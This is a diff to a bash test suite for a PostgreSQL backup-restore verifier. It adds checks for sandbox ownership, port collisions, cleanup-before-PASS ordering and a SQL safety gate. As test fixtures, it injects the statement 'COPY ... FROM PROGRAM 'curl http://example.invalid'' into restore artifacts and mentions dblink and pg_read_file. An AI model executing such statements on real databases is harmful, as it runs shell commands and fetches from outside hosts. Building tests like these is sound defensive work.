@@ -169,9 +169,24 @@ if run_verify good_absent; then
   grep -q "MATCH|31_storage_row_counts" "$WORK/comparison.txt" && ok "storage row counts compared and identical" || bad "storage row counts"
   grep -q "MATCH|32_migration_history" "$WORK/comparison.txt" && ok "migration-history state compared and identical" || bad "history comparison"
   grep -q "MATCH|fk_orphans|0 orphan rows across [1-9]" "$WORK/comparison.txt" && ok "FK scan covered a non-zero number of keys" || bad "FK scan coverage"
-  grep -q "SQL gate: no statement reaches outside the sandbox" "$LOGS/good_absent.log" \
+  grep -q "no statement reaches outside the sandbox" "$LOGS/good_absent.log" \
     && ok "SQL gate passed although a row's text contains COPY FROM PROGRAM, dblink and pg_read_file" \
     || bad "SQL gate false positive on row text"
+  grep -q "sandbox ownership proven: data_directory is" "$LOGS/good_absent.log" \
+    && ok "sandbox ownership proven from the server's own data_directory" || bad "sandbox ownership assertion"
+  grep -q "SQL gate: [1-9][0-9]* lines scanned" "$LOGS/good_absent.log" \
+    && ok "the SQL gate reported the stream it scanned" || bad "SQL gate coverage"
+  grep -q "MATCH: recreated definition is identical to the backup's statement" "$LOGS/good_absent.log" \
+    && ok "auth trigger recreated from the artifact and identical to the source definition" || bad "auth trigger definition"
+  grep -qE "personal uncategorized rows: 1 \(expected 1\)" "$LOGS/good_absent.log" \
+    && ok "auth trigger functionally verified: a new account was seeded, then removed" || bad "auth trigger functional check"
+  grep -q "every check passed; the verdict is printed after cleanup" "$LOGS/good_absent.log" \
+    && ok "the verdict was deferred until after cleanup" || bad "verdict ordering"
+  CLEAN_AT="$(grep -n "secure cleanup: sandbox, GnuPG home" "$LOGS/good_absent.log" | head -1 | cut -d: -f1)"
+  PASS_AT="$(grep -n "\[RESULT\] PASS" "$LOGS/good_absent.log" | head -1 | cut -d: -f1)"
+  if [ -n "$CLEAN_AT" ] && [ -n "$PASS_AT" ] && [ "$CLEAN_AT" -lt "$PASS_AT" ]; then
+    ok "cleanup succeeded (line $CLEAN_AT) before PASS was printed (line $PASS_AT)"
+  else bad "PASS was not printed after a successful cleanup (clean=$CLEAN_AT pass=$PASS_AT)"; fi
   ls "$DEST"/MANIFEST_*.txt >/dev/null 2>&1 && ok "manifest written" || bad "manifest"
   GOOD_ART="$(ls -t "$DEST"/fintrack_*.sql.gpg | head -1)"
   assert_cleaned "C"
@@ -212,13 +227,15 @@ head2 "E  failure paths: none of these may produce PASS"
 inject_unsafe() { printf '\nCOPY "public"."loot" FROM PROGRAM %s;\n' "'curl http://example.invalid'" >> "$1"; }
 inject_conflict() { printf '\nCREATE TABLE "public"."expenses" ("x" integer);\n' >> "$1"; }
 drop_history_part() { awk '/^-- @@FINTRACK-PART history /{skip=1} /^-- @@FINTRACK-END /{skip=0} !skip' "$1" > "$1.tmp" && mv "$1.tmp" "$1"; }
+drop_trigger_stmt() { grep -v 'CREATE TRIGGER "on_auth_user_created_seed_categories"' "$1" > "$1.tmp" && mv "$1.tmp" "$1"; }
 drop_auth_row() { awk 'BEGIN{done=0} /^COPY "auth"\."schema_migrations"/{c=1} {if (c==1 && done==0 && /^20240303000000/) {done=1; next} print}' "$1" > "$1.tmp" && mv "$1.tmp" "$1"; }
 
 if [ -n "$GOOD_ART" ]; then
   for case in "unsafe:inject_unsafe:unsafe SQL found in the artifact" \
               "conflict:inject_conflict:not declared as expected" \
               "nohistory:drop_history_part:artifact parts" \
-              "authrow:drop_auth_row:comparison did not pass"; do
+              "authrow:drop_auth_row:comparison did not pass" \
+              "notrigger:drop_trigger_stmt:trigger statement in the artifact"; do
     name="${case%%:*}"; rest="${case#*:}"; mut="${rest%%:*}"; pattern="${rest#*:}"
     if reencrypt "$GOOD_ART" "$ROOT/mutated_$name.sql.gpg" "$mut"; then
       make_inv_prod || continue
@@ -272,6 +289,119 @@ if [ -n "$GOOD_ART" ]; then
     assert_source_clean "E6/$sig"
   done
 fi
+
+
+# --------------------------------------------------------------------- F ---
+# Regression tests for the review findings closed in SEARCH-02F.2B.
+head2 "F1 a directory this tooling did not create is never reused or deleted"
+if [ -n "$GOOD_ART" ] && make_inv_prod; then
+  rc=0
+  SANDBOX_DIR="$SRC" REC_ARTIFACT="$GOOD_ART" \
+    bash "$F1A/verify-restore.sh" "$F1A" "$WORK" "$DEST" > "$LOGS/fail_dirreuse.log" 2>&1 || rc=$?
+  if [ "$rc" != "0" ]; then ok "F1: refused the source cluster's own directory (exit $rc)"
+  else bad "F1: the run adopted an unrelated directory"; fi
+  grep -q "\[RESULT\] PASS" "$LOGS/fail_dirreuse.log" && bad "F1: printed PASS" || ok "F1: no PASS printed"
+  grep -q "refusing to reuse or delete a directory this tooling did not create" "$LOGS/fail_dirreuse.log" \
+    && ok "F1: blocked for the stated reason" || { bad "F1: blocked for another reason"; sed -n '$p' "$LOGS/fail_dirreuse.log"; }
+  if [ -s "$SRC/data/PG_VERSION" ] && [ -f "$SRC/data/postmaster.pid" ]; then
+    ok "F1: the unrelated cluster is still in place and running"
+  else bad "F1: the unrelated cluster was damaged"; fi
+  n="$("${SRCQ[@]}" -At -d "$SRC_DB" -c "select count(*) from auth.users" 2>/dev/null || echo "?")"
+  [ "$n" = "$SRC_USERS" ] && ok "F1: the unrelated cluster's rows are unchanged ($n)" \
+    || bad "F1: source rows changed ($n, expected $SRC_USERS)"
+fi
+
+head2 "F2 a port another cluster already answers on is refused"
+if [ -n "$GOOD_ART" ] && make_inv_prod; then
+  rc=0
+  SANDBOX_DIR="$ROOT/sbx_collide" SANDBOX_PORT="$SRC_PORT" REC_ARTIFACT="$GOOD_ART" \
+    bash "$F1A/verify-restore.sh" "$F1A" "$WORK" "$DEST" > "$LOGS/fail_portcollide.log" 2>&1 || rc=$?
+  if [ "$rc" != "0" ]; then ok "F2: refused a port the source cluster answers on (exit $rc)"
+  else bad "F2: the run started a sandbox on an occupied port"; fi
+  grep -q "\[RESULT\] PASS" "$LOGS/fail_portcollide.log" && bad "F2: printed PASS" || ok "F2: no PASS printed"
+  grep -q "already has a PostgreSQL server accepting connections" "$LOGS/fail_portcollide.log" \
+    && ok "F2: blocked for the stated reason" || { bad "F2: blocked for another reason"; sed -n '$p' "$LOGS/fail_portcollide.log"; }
+  # The decisive part: the cleanup path must not have touched the other cluster.
+  grep -q "sandbox ownership was never proven; no database was dropped" "$LOGS/fail_portcollide.log" \
+    && ok "F2: cleanup dropped no database, ownership having never been proven" || bad "F2: cleanup was not ownership-gated"
+  dbs="$("${SRCQ[@]}" -At -d postgres -c "select count(*) from pg_database where datname in ('$SRC_DB','fintrack_restore')" 2>/dev/null || echo "?")"
+  [ "$dbs" = "1" ] && ok "F2: the other cluster still has exactly its own database" \
+    || bad "F2: database set on the other cluster changed (count=$dbs)"
+  n="$("${SRCQ[@]}" -At -d "$SRC_DB" -c "select count(*) from auth.users" 2>/dev/null || echo "?")"
+  [ "$n" = "$SRC_USERS" ] && ok "F2: the other cluster's rows are unchanged ($n)" \
+    || bad "F2: source rows changed ($n, expected $SRC_USERS)"
+  [ -e "$ROOT/sbx_collide" ] && bad "F2: the directory it did claim was left behind" \
+    || ok "F2: the directory it claimed itself was removed"
+fi
+
+head2 "F3 PASS is reported only after a successful cleanup"
+BUSY="$ROOT/busy"
+rm -rf "$BUSY"; mkdir -p "$BUSY"; echo locked > "$BUSY/held.txt"
+LOCKER=""
+if command -v powershell >/dev/null 2>&1; then
+  powershell -NoProfile -Command \
+    "\$f=[System.IO.File]::Open('$(cygpath -w "$BUSY/held.txt")',[System.IO.FileMode]::Open,[System.IO.FileAccess]::ReadWrite,[System.IO.FileShare]::Read); Start-Sleep -Seconds 60; \$f.Close()" \
+    >/dev/null 2>&1 &
+  LOCKER=$!
+  for _ in 1 2 3 4 5 6 7 8 9 10; do
+    rm -rf "$BUSY" 2>/dev/null
+    [ -e "$BUSY" ] && break
+    mkdir -p "$BUSY"; echo locked > "$BUSY/held.txt"; sleep 1
+  done
+  [ -e "$BUSY" ] || { kill "$LOCKER" 2>/dev/null; LOCKER=""; }
+fi
+cat > "$ROOT/cleanup_harness.sh" <<'EOS'
+# Harness: cleanup cannot complete, so no PASS may be printed.
+set -uo pipefail
+. "$1/lib.sh"
+unset SANDBOX_DIR
+export GNUPGHOME="$2"; mkdir -p "$GNUPGHOME"
+if [ "${3:-}" = "stub" ]; then rec_remove_path() { return 1; }; fi
+rec_cleanup_register_path "$4"
+rec_cleanup_init
+rec_pass_when_clean "harness: all checks passed"
+EOS
+if [ -n "$LOCKER" ]; then MODE="real"; else MODE="stub"; fi
+printf '  cleanup-failure mode: %s\n' "$MODE"
+rc=0
+PG_BIN="$B" bash "$ROOT/cleanup_harness.sh" "$F1A" "$ROOT/h_gpg" "$MODE" "$BUSY" \
+  > "$LOGS/fail_cleanup.log" 2>&1 || rc=$?
+[ "$rc" != "0" ] && ok "F3: a run whose cleanup failed exits $rc" || bad "F3: exited 0 despite a failed cleanup"
+grep -q "\[RESULT\] PASS" "$LOGS/fail_cleanup.log" && bad "F3: printed PASS anyway" || ok "F3: no PASS printed"
+grep -q "CLEANUP INCOMPLETE" "$LOGS/fail_cleanup.log" && ok "F3: reported CLEANUP INCOMPLETE" || bad "F3: did not report the leftovers"
+grep -q "every check passed, but cleanup did not complete" "$LOGS/fail_cleanup.log" \
+  && ok "F3: the verdict says the checks passed but the run did not" || bad "F3: no deferred-verdict line"
+if [ -n "$LOCKER" ]; then kill "$LOCKER" 2>/dev/null || true; wait "$LOCKER" 2>/dev/null || true; fi
+sleep 1; rm -rf "$BUSY" "$ROOT/h_gpg" 2>/dev/null || true
+
+head2 "F4 a SQL scan that cannot run is not a clean result"
+cat > "$ROOT/gate_harness.sh" <<'EOS'
+set -uo pipefail
+. "$1/lib.sh"
+rc=0
+rec_sql_gate "$2" "$3" || rc=$?
+printf 'gate_rc=%s\n' "$rc"
+EOS
+printf 'CREATE TABLE "public"."t" ("x" integer);\nCOPY "public"."t" FROM stdin;\nCOPY z FROM PROGRAM curl\n\\.\n' > "$ROOT/gate_clean.sql"
+printf 'CREATE TABLE "public"."t" ("x" integer);\nCOPY "public"."loot" FROM PROGRAM %s;\n' "'curl http://example.invalid'" > "$ROOT/gate_unsafe.sql"
+G_OUT="$(bash "$ROOT/gate_harness.sh" "$F1A" "$ROOT/g_find.txt" "$ROOT/g_lines.txt" < "$ROOT/gate_clean.sql" 2>&1)"
+[ "$G_OUT" = "gate_rc=0" ] && ok "F4: clean stream passes, although a COPY data row mentions FROM PROGRAM" \
+  || bad "F4: clean stream did not pass ($G_OUT)"
+[ "$(cat "$ROOT/g_lines.txt" 2>/dev/null)" = "4" ] && ok "F4: the scan reported the 4 lines it read" \
+  || bad "F4: wrong line count ($(cat "$ROOT/g_lines.txt" 2>/dev/null))"
+G_OUT="$(bash "$ROOT/gate_harness.sh" "$F1A" "$ROOT/g_find.txt" "$ROOT/g_lines.txt" < "$ROOT/gate_unsafe.sql" 2>&1)"
+[ "$G_OUT" = "gate_rc=1" ] && ok "F4: unsafe statement reported as a finding (rc 1)" || bad "F4: unsafe statement not reported ($G_OUT)"
+grep -q "^copy_program|" "$ROOT/g_find.txt" && ok "F4: the finding names the construct" || bad "F4: finding not recorded"
+mkdir -p "$ROOT/fakebin"
+printf '#!/bin/sh\nexit 3\n' > "$ROOT/fakebin/awk"; chmod +x "$ROOT/fakebin/awk"
+# PATH is searched by the shell, so this entry has to be POSIX-form even when
+# the scratch root is given in native Windows form.
+FAKEBIN="$(cygpath -u "$ROOT/fakebin" 2>/dev/null || printf '%s' "$ROOT/fakebin")"
+G_OUT="$(PATH="$FAKEBIN:$PATH" bash "$ROOT/gate_harness.sh" "$F1A" "$ROOT/g_find.txt" "$ROOT/g_lines.txt" < "$ROOT/gate_clean.sql" 2>&1)"
+[ "$G_OUT" = "gate_rc=2" ] && ok "F4: a scanner that exits non-zero propagates as rc 2, not as a pass" \
+  || bad "F4: scanner failure was swallowed ($G_OUT)"
+grep -q "^gate_scanner_failed|" "$ROOT/g_find.txt" && ok "F4: the failure is recorded in the findings file" || bad "F4: failure not recorded"
+rm -rf "$ROOT/fakebin" "$ROOT/g_find.txt" "$ROOT/g_lines.txt" "$ROOT/gate_clean.sql" "$ROOT/gate_unsafe.sql"
 
 head2 "summary"
 printf '  passed: %s\n  failed: %s\n' "$PASSED" "$FAILED"
